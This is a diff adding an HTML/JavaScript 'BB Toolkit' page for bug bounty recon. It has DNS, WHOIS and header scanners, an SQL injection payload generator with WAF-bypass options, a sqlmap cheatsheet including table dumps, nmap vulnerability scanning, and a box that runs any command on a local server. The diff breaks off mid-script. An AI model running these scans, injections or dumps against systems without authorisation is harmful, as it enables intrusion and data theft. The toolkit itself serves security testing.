@@ -1,0 +1,1137 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>BB Toolkit</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&display=swap" rel="stylesheet"/>
+<style>
+:root {
+  --bg: #030a03;
+  --panel: #080f08;
+  --border: #0f3a0f;
+  --green: #00ff41;
+  --green2: #00cc33;
+  --green3: #004d14;
+  --dim: #005510;
+  --text: #ccffcc;
+  --muted: #446644;
+  --red: #ff2244;
+  --yellow: #ffcc00;
+  --cyan: #00ffee;
+}
+* { margin:0; padding:0; box-sizing:border-box; }
+html { scroll-behavior: smooth; }
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'Share Tech Mono', monospace;
+  min-height: 100vh;
+  overflow-x: hidden;
+}
+
+/* Scanline overlay */
+body::before {
+  content:'';
+  position:fixed;
+  inset:0;
+  background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,255,65,0.015) 2px, rgba(0,255,65,0.015) 4px);
+  pointer-events:none;
+  z-index:9999;
+}
+
+/* Grid bg */
+body::after {
+  content:'';
+  position:fixed;
+  inset:0;
+  background-image: linear-gradient(rgba(0,255,65,0.03) 1px, transparent 1px), linear-gradient(90deg, rgba(0,255,65,0.03) 1px, transparent 1px);
+  background-size: 40px 40px;
+  pointer-events:none;
+  z-index:0;
+}
+
+.wrap { position:relative; z-index:1; max-width:480px; margin:0 auto; padding:16px; }
+
+/* HEADER */
+header {
+  border: 1px solid var(--border);
+  padding: 16px;
+  margin-bottom: 16px;
+  position: relative;
+  background: var(--panel);
+}
+header::before {
+  content: '';
+  position: absolute;
+  top:0; left:0; right:0;
+  height: 2px;
+  background: linear-gradient(90deg, transparent, var(--green), transparent);
+  animation: scanH 3s linear infinite;
+}
+@keyframes scanH {
+  0% { transform: translateX(-100%); }
+  100% { transform: translateX(100%); }
+}
+.header-top {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  margin-bottom: 6px;
+}
+.logo {
+  font-family: 'Rajdhani', sans-serif;
+  font-size: 1.4rem;
+  font-weight: 700;
+  color: var(--green);
+  letter-spacing: 0.15em;
+  text-shadow: 0 0 20px var(--green);
+}
+.status {
+  font-size: 0.65rem;
+  color: var(--green2);
+  display: flex;
+  align-items: center;
+  gap: 6px;
+}
+.dot {
+  width: 6px; height: 6px;
+  border-radius: 50%;
+  background: var(--green);
+  box-shadow: 0 0 8px var(--green);
+  animation: blink 1.2s ease-in-out infinite;
+}
+@keyframes blink { 0%,100%{opacity:1} 50%{opacity:0.2} }
+.header-sub {
+  font-size: 0.65rem;
+  color: var(--muted);
+  letter-spacing: 0.1em;
+}
+
+/* TABS */
+.tabs {
+  display: flex;
+  gap: 4px;
+  margin-bottom: 12px;
+  overflow-x: auto;
+  padding-bottom: 4px;
+  scrollbar-width: none;
+}
+.tabs::-webkit-scrollbar { display:none; }
+.tab {
+  flex-shrink: 0;
+  padding: 6px 12px;
+  border: 1px solid var(--border);
+  background: var(--panel);
+  color: var(--muted);
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 0.65rem;
+  cursor: pointer;
+  letter-spacing: 0.08em;
+  transition: all 0.2s;
+  white-space: nowrap;
+}
+.tab:hover { border-color: var(--green2); color: var(--green2); }
+.tab.active {
+  border-color: var(--green);
+  color: var(--green);
+  background: var(--green3);
+  box-shadow: 0 0 12px rgba(0,255,65,0.15);
+}
+
+/* PANELS */
+.panel { display: none; }
+.panel.active { display: block; }
+
+/* CARD */
+.card {
+  border: 1px solid var(--border);
+  background: var(--panel);
+  padding: 14px;
+  margin-bottom: 12px;
+  position: relative;
+}
+.card-title {
+  font-family: 'Rajdhani', sans-serif;
+  font-size: 0.8rem;
+  font-weight: 600;
+  color: var(--green);
+  letter-spacing: 0.15em;
+  margin-bottom: 10px;
+  text-transform: uppercase;
+}
+.card-title span {
+  color: var(--muted);
+  font-size: 0.65rem;
+  font-family: 'Share Tech Mono', monospace;
+  font-weight: 400;
+}
+
+/* INPUT */
+.input-row {
+  display: flex;
+  gap: 6px;
+  margin-bottom: 10px;
+}
+input[type=text] {
+  flex:1;
+  background: #000;
+  border: 1px solid var(--border);
+  color: var(--green);
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 0.75rem;
+  padding: 8px 10px;
+  outline: none;
+  transition: border-color 0.2s;
+}
+input[type=text]:focus { border-color: var(--green); box-shadow: 0 0 8px rgba(0,255,65,0.1); }
+input[type=text]::placeholder { color: var(--muted); }
+
+/* BUTTON */
+btn, .btn {
+  display: inline-block;
+  padding: 8px 14px;
+  border: 1px solid var(--green2);
+  background: var(--green3);
+  color: var(--green);
+  font-family: 'Share Tech Mono', monospace;
+  font-size: 0.7rem;
+  cursor: pointer;
+  letter-spacing: 0.08em;
+  transition: all 0.15s;
+  white-space: nowrap;
+}
+.btn:hover { background: var(--dim); box-shadow: 0 0 12px rgba(0,255,65,0.2); }
+.btn:active { transform: scale(0.97); }
+.btn-red { border-color: var(--red); background: #1a0008; color: var(--red); }
+.btn-red:hover { background: #2a0010; }
+.btn-cyan { border-color: var(--cyan); background: #001a18; color: var(--cyan); }
+
+/* OUTPUT */
+.output {
+  background: #000;
+  border: 1px solid var(--border);
+  padding: 10px;
+  font-size: 0.68rem;
+  min-height: 80px;
+  max-height: 280px;
+  overflow-y: auto;
+  line-height: 1.6;
+  white-space: pre-wrap;
+  word-break: break-all;
+}
+.output::-webkit-scrollbar { width: 4px; }
+.output::-webkit-scrollbar-track { background: #000; }
+.output::-webkit-scrollbar-thumb { background: var(--green3); }
+
+.line-ok { color: var(--green); }
+.line-warn { color: var(--yellow); }
+.line-err { color: var(--red); }
+.line-info { color: var(--cyan); }
+.line-muted { color: var(--muted); }
+
+/* LOADING */
+.loading { color: var(--green2); animation: pulse 0.8s ease-in-out infinite; }
+@keyframes pulse { 0%,100%{opacity:1} 50%{opacity:0.3} }
+
+/* BADGE */
+.badge {
+  display: inline-block;
+  padding: 2px 6px;
+  font-size: 0.6rem;
+  border: 1px solid;
+  margin: 2px;
+}
+.badge-green { color: var(--green); border-color: var(--green2); background: var(--green3); }
+.badge-red { color: var(--red); border-color: var(--red); background: #1a0008; }
+.badge-yellow { color: var(--yellow); border-color: var(--yellow); background: #1a1000; }
+.badge-cyan { color: var(--cyan); border-color: var(--cyan); background: #001a18; }
+
+/* DIVIDER */
+.divider {
+  border: none;
+  border-top: 1px solid var(--border);
+  margin: 10px 0;
+}
+
+/* CHECKLIST */
+.checklist { list-style: none; }
+.checklist li {
+  padding: 4px 0;
+  font-size: 0.68rem;
+  display: flex;
+  gap: 8px;
+  align-items: flex-start;
+}
+.check-icon { flex-shrink:0; margin-top:1px; }
+
+/* SMALL LABEL */
+.label {
+  font-size: 0.6rem;
+  color: var(--muted);
+  letter-spacing: 0.1em;
+  text-transform: uppercase;
+  margin-bottom: 4px;
+}
+
+/* FOOTER */
+footer {
+  text-align: center;
+  padding: 16px;
+  font-size: 0.6rem;
+  color: var(--muted);
+  border-top: 1px solid var(--border);
+  margin-top: 8px;
+}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header>
+  <div class="header-top">
+    <div class="logo">// BB_TOOLKIT</div>
+    <div id="server-status" class="status"><div class="dot" style="background:var(--yellow)"></div>CHECKING...</div>
+  </div>
+  <div class="header-sub">> bug bounty recon suite v1.0 — ethical use only</div>
+  <hr class="divider"/>
+  <div class="label">termux server</div>
+  <div class="input-row" style="margin-bottom:6px">
+    <input type="text" id="server-url" value="http://localhost:5000" style="font-size:0.65rem"/>
+    <div class="btn btn-cyan" onclick="updateServer()">SET</div>
+    <div class="btn" onclick="checkServer()">PING</div>
+  </div>
+  <div id="tools-status" style="font-size:0.65rem; color:var(--muted); min-height:18px">checking tools...</div>
+</header>
+
+<div class="tabs">
+  <div class="tab active" onclick="switchTab('recon')">RECON</div>
+  <div class="tab" onclick="switchTab('headers')">HEADERS</div>
+  <div class="tab" onclick="switchTab('sqli')">SQLI</div>
+  <div class="tab" onclick="switchTab('subdomain')">SUBDOMAIN</div>
+  <div class="tab" onclick="switchTab('terminal')">TERMINAL</div>
+  <div class="tab" onclick="switchTab('checklist')">CHECKLIST</div>
+</div>
+
+<!-- RECON -->
+<div class="panel active" id="panel-recon">
+  <div class="card">
+    <div class="card-title">WHOIS LOOKUP <span>// domain registration info</span></div>
+    <div class="label">target domain</div>
+    <div class="input-row">
+      <input type="text" id="whois-input" placeholder="example.com"/>
+      <div class="btn" onclick="doWhois()">RUN</div>
+    </div>
+    <div class="output" id="whois-out">> awaiting target...</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">DNS RECORDS <span>// A, MX, NS, TXT</span></div>
+    <div class="label">target domain</div>
+    <div class="input-row">
+      <input type="text" id="dns-input" placeholder="example.com"/>
+      <div class="btn" onclick="doDNS()">QUERY</div>
+    </div>
+    <div class="output" id="dns-out">> awaiting target...</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">IP INFO <span>// geolocation & ASN</span></div>
+    <div class="label">IP address or domain</div>
+    <div class="input-row">
+      <input type="text" id="ip-input" placeholder="8.8.8.8 or domain"/>
+      <div class="btn" onclick="doIPInfo()">LOOKUP</div>
+    </div>
+    <div class="output" id="ip-out">> awaiting target...</div>
+  </div>
+</div>
+
+<!-- HEADERS -->
+<div class="panel" id="panel-headers">
+  <div class="card">
+    <div class="card-title">SECURITY HEADERS <span>// analyze HTTP headers</span></div>
+    <div class="label">target URL</div>
+    <div class="input-row">
+      <input type="text" id="header-input" placeholder="https://example.com"/>
+      <div class="btn" onclick="doHeaders()">SCAN</div>
+    </div>
+    <div class="output" id="header-out">> awaiting target...</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SECURITY SCORE <span>// header grading</span></div>
+    <div id="score-display" style="min-height:60px; display:flex; align-items:center; justify-content:center; color:var(--muted); font-size:0.7rem;">
+      run header scan first
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">HEADER REFERENCE <span>// what to look for</span></div>
+    <ul class="checklist">
+      <li><span class="check-icon line-ok">✓</span><span><span class="line-ok">Content-Security-Policy</span> — prevents XSS</span></li>
+      <li><span class="check-icon line-ok">✓</span><span><span class="line-ok">X-Frame-Options</span> — prevents clickjacking</span></li>
+      <li><span class="check-icon line-ok">✓</span><span><span class="line-ok">Strict-Transport-Security</span> — forces HTTPS</span></li>
+      <li><span class="check-icon line-ok">✓</span><span><span class="line-ok">X-Content-Type-Options</span> — prevents MIME sniff</span></li>
+      <li><span class="check-icon line-ok">✓</span><span><span class="line-ok">Permissions-Policy</span> — restricts browser APIs</span></li>
+      <li><span class="check-icon line-warn">!</span><span><span class="line-warn">Server header</span> — reveals tech stack (bad)</span></li>
+      <li><span class="check-icon line-warn">!</span><span><span class="line-warn">X-Powered-By</span> — reveals framework (bad)</span></li>
+    </ul>
+  </div>
+</div>
+
+<!-- SQLI -->
+<div class="panel" id="panel-sqli">
+  <div class="card">
+    <div class="card-title">SQLI PAYLOAD GENERATOR <span>// for authorized testing only</span></div>
+    <div class="label">payload type</div>
+    <div style="display:flex; flex-wrap:wrap; gap:6px; margin-bottom:10px;">
+      <div class="btn" onclick="genPayload('basic')">BASIC</div>
+      <div class="btn" onclick="genPayload('union')">UNION</div>
+      <div class="btn" onclick="genPayload('blind')">BLIND</div>
+      <div class="btn" onclick="genPayload('waf')">WAF BYPASS</div>
+      <div class="btn" onclick="genPayload('error')">ERROR</div>
+    </div>
+    <div class="output" id="sqli-out">> select payload type...</div>
+    <div style="margin-top:8px; display:flex; gap:6px;">
+      <div class="btn" onclick="copyPayloads()">COPY ALL</div>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SQLI INDICATORS <span>// what to look for in response</span></div>
+    <ul class="checklist">
+      <li><span class="check-icon line-err">▶</span><span>SQL syntax error in response</span></li>
+      <li><span class="check-icon line-err">▶</span><span>MySQL/ORA/MSSQL error messages</span></li>
+      <li><span class="check-icon line-err">▶</span><span>Response time delay (blind)</span></li>
+      <li><span class="check-icon line-err">▶</span><span>Different content with TRUE vs FALSE condition</span></li>
+      <li><span class="check-icon line-err">▶</span><span>Extra rows/data in response</span></li>
+      <li><span class="check-icon line-warn">!</span><span>Always test on <span class="line-ok">authorized targets only</span></span></li>
+    </ul>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SQLMAP CHEATSHEET <span>// common flags</span></div>
+    <div class="output" id="sqlmap-ref" style="min-height:auto;">
+<span class="line-info"># Basic scan</span>
+<span class="line-ok">sqlmap -u "url?id=1" --dbs</span>
+
+<span class="line-info"># With cookie</span>
+<span class="line-ok">sqlmap -u "url" --cookie="sess=x"</span>
+
+<span class="line-info"># WAF bypass</span>
+<span class="line-ok">sqlmap -u "url?id=1" --tamper=space2comment</span>
+
+<span class="line-info"># Get tables</span>
+<span class="line-ok">sqlmap -u "url?id=1" -D dbname --tables</span>
+
+<span class="line-info"># Get columns</span>
+<span class="line-ok">sqlmap -u "url?id=1" -D db -T tbl --columns</span>
+
+<span class="line-info"># Dump data</span>
+<span class="line-ok">sqlmap -u "url?id=1" -D db -T tbl --dump</span>
+
+<span class="line-info"># Level & risk</span>
+<span class="line-ok">sqlmap -u "url?id=1" --level=3 --risk=2</span></div>
+  </div>
+</div>
+
+<!-- SUBDOMAIN -->
+<div class="panel" id="panel-subdomain">
+  <div class="card">
+    <div class="card-title">SUBDOMAIN WORDLIST <span>// common subdomains</span></div>
+    <div class="label">base domain</div>
+    <div class="input-row">
+      <input type="text" id="sub-input" placeholder="example.com"/>
+      <div class="btn" onclick="genSubdomains()">GENERATE</div>
+    </div>
+    <div class="output" id="sub-out">> awaiting domain...</div>
+    <div style="margin-top:8px; display:flex; gap:6px;">
+      <div class="btn" onclick="copySubdomains()">COPY LIST</div>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">DNS BRUTE FORCE TOOLS <span>// recommended</span></div>
+    <ul class="checklist">
+      <li><span class="check-icon line-info">→</span><span><span class="line-cyan">subfinder</span> — passive subdomain enum</span></li>
+      <li><span class="check-icon line-info">→</span><span><span class="line-cyan">amass</span> — comprehensive recon</span></li>
+      <li><span class="check-icon line-info">→</span><span><span class="line-cyan">assetfinder</span> — fast & lightweight</span></li>
+      <li><span class="check-icon line-info">→</span><span><span class="line-cyan">crt.sh</span> — certificate transparency</span></li>
+      <li><span class="check-icon line-info">→</span><span><span class="line-cyan">dnsx</span> — DNS resolver</span></li>
+    </ul>
+    <hr class="divider"/>
+    <div class="label">online recon sites</div>
+    <div style="display:flex; flex-wrap:wrap; gap:4px; margin-top:6px;">
+      <span class="badge badge-cyan">crt.sh</span>
+      <span class="badge badge-cyan">shodan.io</span>
+      <span class="badge badge-cyan">censys.io</span>
+      <span class="badge badge-cyan">dnsdumpster.com</span>
+      <span class="badge badge-cyan">securitytrails.com</span>
+      <span class="badge badge-cyan">virustotal.com</span>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">INTERESTING SUBDOMAINS <span>// high value targets</span></div>
+    <div class="output" style="min-height:auto;">
+<span class="line-warn">admin.</span>     → admin panels
+<span class="line-warn">api.</span>       → API endpoints
+<span class="line-warn">dev.</span>       → development env
+<span class="line-warn">staging.</span>  → staging env
+<span class="line-warn">test.</span>     → test environment
+<span class="line-warn">beta.</span>     → beta features
+<span class="line-warn">internal.</span>→ internal tools
+<span class="line-warn">vpn.</span>      → VPN endpoints
+<span class="line-warn">mail.</span>     → mail server
+<span class="line-warn">ftp.</span>      → file transfer</div>
+  </div>
+</div>
+
+<!-- CHECKLIST -->
+<div class="panel" id="panel-checklist">
+  <div class="card">
+    <div class="card-title">BUG BOUNTY CHECKLIST <span>// OWASP Top 10</span></div>
+    <div id="checklist-items"></div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">PLATFORMS <span>// where to hunt</span></div>
+    <ul class="checklist">
+      <li><span class="check-icon line-ok">★</span><span><span class="line-ok">HackerOne</span> — hackerone.com</span></li>
+      <li><span class="check-icon line-ok">★</span><span><span class="line-ok">Bugcrowd</span> — bugcrowd.com</span></li>
+      <li><span class="check-icon line-ok">★</span><span><span class="line-ok">YesWeHack</span> — yeswehack.com</span></li>
+      <li><span class="check-icon line-ok">★</span><span><span class="line-ok">Intigriti</span> — intigriti.com</span></li>
+      <li><span class="check-icon line-warn">→</span><span><span class="line-warn">BSSN</span> — bug bounty pemerintah Indo</span></li>
+    </ul>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SEVERITY GUIDE <span>// bounty range</span></div>
+    <ul class="checklist">
+      <li><span class="check-icon line-err">■</span><span><span class="line-err">CRITICAL</span> — RCE, Auth bypass → $1000-$50000+</span></li>
+      <li><span class="check-icon" style="color:#ff8800">■</span><span style="color:#ff8800">HIGH</span><span> — SQLi, XXE, SSRF → $500-$5000</span></li>
+      <li><span class="check-icon line-warn">■</span><span><span class="line-warn">MEDIUM</span> — XSS, IDOR → $100-$1000</span></li>
+      <li><span class="check-icon line-ok">■</span><span><span class="line-ok">LOW</span> — Info disc, headers → $50-$500</span></li>
+      <li><span class="check-icon line-muted">■</span><span><span class="line-muted">INFO</span> — Best practices → $0-$100</span></li>
+    </ul>
+  </div>
+</div>
+
+<!-- TERMINAL -->
+<div class="panel" id="panel-terminal">
+  <div class="card">
+    <div class="card-title">NMAP SCAN <span>// port & service detection</span></div>
+    <div class="label">target</div>
+    <div class="input-row">
+      <input type="text" id="nmap-input" placeholder="example.com or IP"/>
+      <select id="nmap-type" style="background:#000;border:1px solid var(--border);color:var(--green);font-family:'Share Tech Mono',monospace;font-size:0.65rem;padding:8px">
+        <option value="quick">QUICK</option>
+        <option value="basic">BASIC</option>
+        <option value="ports">ALL PORTS</option>
+        <option value="vuln">VULN SCAN</option>
+      </select>
+    </div>
+    <div class="btn" onclick="doNmap()" style="margin-bottom:10px;width:100%;text-align:center">RUN NMAP</div>
+    <div class="output" id="nmap-out">> awaiting target... (requires termux server)</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SUBFINDER <span>// passive subdomain enum</span></div>
+    <div class="label">target domain</div>
+    <div class="input-row">
+      <input type="text" id="subfinder-input" placeholder="example.com"/>
+      <div class="btn" onclick="doSubfinder()">RUN</div>
+    </div>
+    <div class="output" id="subfinder-out">> awaiting target... (requires termux server)</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SQLMAP <span>// automated sqli testing</span></div>
+    <div class="label">target URL (with parameter)</div>
+    <div class="input-row">
+      <input type="text" id="sqlmap-input" placeholder="https://site.com/page?id=1"/>
+    </div>
+    <div style="display:flex;gap:6px;margin-bottom:10px">
+      <select id="sqli-level" style="background:#000;border:1px solid var(--border);color:var(--green);font-family:'Share Tech Mono',monospace;font-size:0.65rem;padding:6px;flex:1">
+        <option value="1">Level 1</option>
+        <option value="2">Level 2</option>
+        <option value="3">Level 3</option>
+      </select>
+      <select id="sqli-risk" style="background:#000;border:1px solid var(--border);color:var(--green);font-family:'Share Tech Mono',monospace;font-size:0.65rem;padding:6px;flex:1">
+        <option value="1">Risk 1</option>
+        <option value="2">Risk 2</option>
+        <option value="3">Risk 3</option>
+      </select>
+      <div class="btn btn-red" onclick="doSqlmap()">RUN</div>
+    </div>
+    <div class="output" id="sqlmap-out">> awaiting target... (requires termux server)</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">CUSTOM CMD <span>// run any command</span></div>
+    <div class="label">command</div>
+    <div class="input-row">
+      <input type="text" id="custom-input" placeholder="curl -sI https://example.com"/>
+      <div class="btn" onclick="doCustom()">RUN</div>
+    </div>
+    <div class="output" id="custom-out">> awaiting command...</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title">SETUP GUIDE <span>// termux install</span></div>
+    <div class="output" style="min-height:auto;">
+<span class="line-info"># 1. Install deps di Termux</span>
+<span class="line-ok">pkg update && pkg upgrade</span>
+<span class="line-ok">pkg install python curl nmap dnsutils</span>
+<span class="line-ok">pip install flask flask-cors requests sqlmap</span>
+
+<span class="line-info"># 2. Taruh server.py di Termux</span>
+<span class="line-ok">cd ~ && nano server.py</span>
+<span class="line-muted">(paste isi server.py, Ctrl+X save)</span>
+
+<span class="line-info"># 3. Jalanin server</span>
+<span class="line-ok">python server.py</span>
+
+<span class="line-info"># 4. Buka toolkit di browser</span>
+<span class="line-ok">http://localhost:5000 sudah running!</span>
+<span class="line-muted">buka toolkit.html, server sudah connect</span>
+
+<span class="line-info"># Optional: install subfinder</span>
+<span class="line-ok">pkg install golang</span>
+<span class="line-ok">go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest</span></div>
+  </div>
+</div>
+
+<footer>// BB_TOOLKIT — for authorized security testing only //<br>use responsibly. happy hunting. 🎯</footer>
+
+</div>
+
+<script>
+// ─── SERVER CONFIG ───
+let SERVER = "http://localhost:5000";
+let serverOnline = false;
+
+function updateServer() {
+  SERVER = document.getElementById('server-url').value.trim();
+  checkServer();
+}
+
+async function checkServer() {
+  document.getElementById('server-status').innerHTML = `<span class="loading">● CHECKING...</span>`;
+  try {
+    const r = await fetch(SERVER + "/ping", {signal: AbortSignal.timeout(3000)});
+    const d = await r.json();
+    serverOnline = true;
+    document.getElementById('server-status').innerHTML = `<span class="line-ok">● TERMUX ONLINE</span>`;
+    const tr = await fetch(SERVER + "/info");
+    const td = await tr.json();
+    let tools = Object.entries(td.tools).map(([k,v]) =>
+      `<span class="${v?'badge-green':'badge-red'} badge">${k}</span>`
+    ).join('');
+    document.getElementById('tools-status').innerHTML = tools;
+  } catch(e) {
+    serverOnline = false;
+    document.getElementById('server-status').innerHTML = `<span class="line-warn">● TERMUX OFFLINE</span>`;
+    document.getElementById('tools-status').innerHTML = `<span class="line-muted" style="font-size:0.65rem">jalanin server.py di termux dulu</span>`;
+  }
+}
+
+async function callServer(endpoint) {
+  if (!serverOnline) throw new Error("termux server offline — jalanin server.py dulu!");
+  const r = await fetch(SERVER + endpoint);
+  return await r.json();
+}
+
+// Tab switching
+function switchTab(name) {
+  document.querySelectorAll('.tab').forEach((t,i) => {
+    const names = ['recon','headers','sqli','subdomain','terminal','checklist'];
+    t.classList.toggle('active', names[i] === name);
+  });
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+  document.getElementById('panel-'+name).classList.add('active');
+}
+
+// Output helper
+function setOut(id, html) {
+  document.getElementById(id).innerHTML = html;
+}
+function appendOut(id, html) {
+  document.getElementById(id).innerHTML += html + '\n';
+}
+
+// Loading
+function loading(id) {
+  setOut(id, '<span class="loading">> scanning...</span>');
+}
+
+// WHOIS via public API
+async function doWhois() {
+  const domain = document.getElementById('whois-input').value.trim().replace(/https?:\/\//,'').split('/')[0];
+  if (!domain) return;
+  loading('whois-out');
+  try {
+    // Use whois.freeaiapi.xyz which supports CORS
+    const r = await fetch(`https://api.whoisfreaks.com/v1.0/whois?whois=live&domainName=${domain}&apiKey=free`);
+    let out = `<span class="line-ok">> WHOIS: ${domain}</span>\n`;
+    out += `<span class="line-muted">─────────────────────</span>\n`;
+
+    // Fallback: use allorigins to proxy RDAP
+    const proxy = await fetch(`https://api.allorigins.win/get?url=${encodeURIComponent('https://rdap.org/domain/'+domain)}`);
+    const pdata = await proxy.json();
+    const d = JSON.parse(pdata.contents);
+
+    if (d.ldhName) out += `<span class="line-info">DOMAIN  </span> ${d.ldhName}\n`;
+    if (d.status) out += `<span class="line-info">STATUS  </span> ${d.status.join(', ')}\n`;
+    if (d.events) {
+      d.events.forEach(e => {
+        const date = new Date(e.eventDate).toLocaleDateString('id-ID');
+        out += `<span class="line-info">${e.eventAction.toUpperCase().padEnd(10)}</span> ${date}\n`;
+      });
+    }
+    if (d.nameservers) {
+      out += `<span class="line-info">NS      </span> ${d.nameservers.map(n=>n.ldhName).join(', ')}\n`;
+    }
+    if (d.entities) {
+      d.entities.forEach(e => {
+        if (e.roles) out += `<span class="line-warn">ENTITY  </span> ${e.roles.join('/')} — ${e.handle||'N/A'}\n`;
+      });
+    }
+    if (d.links) {
+      const self = d.links.find(l=>l.rel==='self');
+      if (self) out += `<span class="line-muted">REF     </span> ${self.href}\n`;
+    }
+    setOut('whois-out', out);
+  } catch(e) {
+    setOut('whois-out', `<span class="line-err">> error: ${e.message}</span>\n<span class="line-warn">> tip: coba domain .com/.id/.net</span>`);
+  }
+}
+
+// DNS via DNS-over-HTTPS
+async function doDNS() {
+  const domain = document.getElementById('dns-input').value.trim().replace(/https?:\/\//,'').split('/')[0];
+  if (!domain) return;
+  loading('dns-out');
+  const types = ['A','AAAA','MX','NS','TXT','CNAME'];
+  let out = `<span class="line-ok">> DNS: ${domain}</span>\n<span class="line-muted">─────────────────────</span>\n`;
+  for (const type of types) {
+    try {
+      const r = await fetch(`https://dns.google/resolve?name=${domain}&type=${type}`);
+      const d = await r.json();
+      if (d.Answer && d.Answer.length > 0) {
+        out += `\n<span class="line-warn">[${type}]</span>\n`;
+        d.Answer.forEach(a => {
+          out += `  <span class="line-info">→</span> ${a.data}\n`;
+        });
+      }
+    } catch(e) {}
+  }
+  setOut('dns-out', out);
+}
+
+// IP Info
+async function doIPInfo() {
+  let target = document.getElementById('ip-input').value.trim().replace(/https?:\/\//,'').split('/')[0];
+  if (!target) return;
+  loading('ip-out');
+  try {
+    const r = await fetch(`https://ipapi.co/${target}/json/`);
+    const d = await r.json();
+    if (d.error) throw new Error(d.reason);
+    let out = `<span class="line-ok">> IP INFO: ${d.ip}</span>\n`;
+    out += `<span class="line-muted">─────────────────────</span>\n`;
+    out += `<span class="line-info">HOSTNAME</span> ${d.hostname||'N/A'}\n`;
+    out += `<span class="line-info">CITY    </span> ${d.city||'N/A'}\n`;
+    out += `<span class="line-info">REGION  </span> ${d.region||'N/A'}\n`;
+    out += `<span class="line-info">COUNTRY </span> ${d.country_name||'N/A'} (${d.country||'N/A'})\n`;
+    out += `<span class="line-info">ORG/ASN </span> ${d.org||'N/A'}\n`;
+    out += `<span class="line-info">TIMEZONE</span> ${d.timezone||'N/A'}\n`;
+    out += `<span class="line-info">LAT/LON </span> ${d.latitude}, ${d.longitude}\n`;
+    if (d.hosting) out += `<span class="line-warn">⚠ HOSTING/DATACENTER IP</span>\n`;
+    setOut('ip-out', out);
+  } catch(e) {
+    setOut('ip-out', `<span class="line-err">> error: ${e.message}</span>`);
+  }
+}
+
+// Headers check via allorigins proxy
+async function doHeaders() {
+  let url = document.getElementById('header-input').value.trim();
+  if (!url.startsWith('http')) url = 'https://' + url;
+  loading('header-out');
+  document.getElementById('score-display').innerHTML = '<span class="loading">analyzing...</span>';
+
+  const secHeaders = [
+    { name: 'content-security-policy', label: 'Content-Security-Policy', critical: true },
+    { name: 'x-frame-options', label: 'X-Frame-Options', critical: true },
+    { name: 'strict-transport-security', label: 'Strict-Transport-Security', critical: true },
+    { name: 'x-content-type-options', label: 'X-Content-Type-Options', critical: false },
+    { name: 'referrer-policy', label: 'Referrer-Policy', critical: false },
+    { name: 'permissions-policy', label: 'Permissions-Policy', critical: false },
+    { name: 'x-xss-protection', label: 'X-XSS-Protection', critical: false },
+  ];
+  const badHeaders = ['server','x-powered-by','x-aspnet-version','x-aspnetmvc-version'];
+
+  try {
+    const proxyUrl = `https://api.allorigins.win/get?url=${encodeURIComponent(url)}`;
+    const r = await fetch(proxyUrl);
+    const data = await r.json();
+
+    // Parse headers from allorigins response
+    const headers = {};
+    if (data.headers) {
+      Object.entries(data.headers).forEach(([k,v]) => {
+        headers[k.toLowerCase()] = v;
+      });
+    }
+
+    let out = `<span class="line-ok">> HEADERS: ${new URL(url).hostname}</span>\n`;
+    out += `<span class="line-muted">─────────────────────</span>\n\n`;
+
+    let score = 0;
+    let findings = [];
+
+    // Check security headers
+    out += `<span class="line-info">SECURITY HEADERS:</span>\n`;
+    secHeaders.forEach(h => {
+      if (headers[h.name]) {
+        out += `<span class="line-ok">✓ ${h.label}</span>\n  ${headers[h.name].substring(0,60)}${headers[h.name].length>60?'...':''}\n`;
+        score += h.critical ? 20 : 10;
+      } else {
+        out += `<span class="line-err">✗ ${h.label} — MISSING</span>\n`;
+        findings.push({ sev: h.critical ? 'HIGH' : 'MEDIUM', msg: `Missing ${h.label}` });
+      }
+    });
+
+    // Check bad headers
+    out += `\n<span class="line-info">INFO DISCLOSURE:</span>\n`;
+    badHeaders.forEach(h => {
+      if (headers[h]) {
+        out += `<span class="line-warn">⚠ ${h}: ${headers[h]}</span>\n`;
+        findings.push({ sev: 'LOW', msg: `${h} exposes: ${headers[h]}` });
+        score = Math.max(0, score - 5);
+      } else {
+        out += `<span class="line-ok">✓ ${h} — not exposed</span>\n`;
+      }
+    });
+
+    // All headers dump
+    out += `\n<span class="line-info">ALL HEADERS:</span>\n`;
+    if (data.headers) {
+      Object.entries(data.headers).forEach(([k,v]) => {
+        out += `<span class="line-muted">${k}:</span> ${String(v).substring(0,80)}\n`;
+      });
+    } else {
+      out += `<span class="line-muted">header dump not available via proxy</span>\n`;
+    }
+
+    setOut('header-out', out);
+
+    // Score display
+    const grade = score >= 90 ? 'A' : score >= 70 ? 'B' : score >= 50 ? 'C' : score >= 30 ? 'D' : 'F';
+    const gradeColor = grade === 'A' ? 'line-ok' : grade === 'B' ? 'line-info' : grade === 'C' ? 'line-warn' : 'line-err';
+    let scoreHtml = `<div style="text-align:center">
+      <div style="font-size:2.5rem; font-family:'Rajdhani',sans-serif; font-weight:700;" class="${gradeColor}">${grade}</div>
+      <div style="font-size:0.65rem; color:var(--muted)">SCORE: ${Math.min(score,100)}/100</div>
+      <div style="margin-top:8px; display:flex; flex-wrap:wrap; gap:4px; justify-content:center;">`;
+    findings.slice(0,5).forEach(f => {
